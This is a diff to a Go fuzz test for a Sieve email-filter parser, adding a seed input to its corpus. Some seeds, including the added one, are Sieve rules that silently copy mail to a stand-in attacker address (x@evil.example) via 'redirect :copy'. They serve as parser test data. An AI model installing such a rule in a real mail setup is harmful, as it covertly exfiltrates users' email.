@@ -1151,6 +1151,7 @@ func FuzzParseSieveFilter(f *testing.F) {
 	// parser must walk any input without panicking or running off the buffer.
 	f.Add("require [\"copy\"];\nif true\n{\n\tredirect :copy \"x@evil.example\";\n}\n")
 	f.Add("if header :contains \"subject\" \"x\" { redirect \"a@b.com\"; keep; }")
+	f.Add("set \"d\" \"x@evil.example\"; redirect :copy \"${d} (@${hex:24}{d})\";")
 	f.Add("/* unterminated block comment redirect \"x@y\"")
 	f.Add("redirect :copy") // tag, no dest, no semicolon
 	f.Add("if { }")         // empty test and block
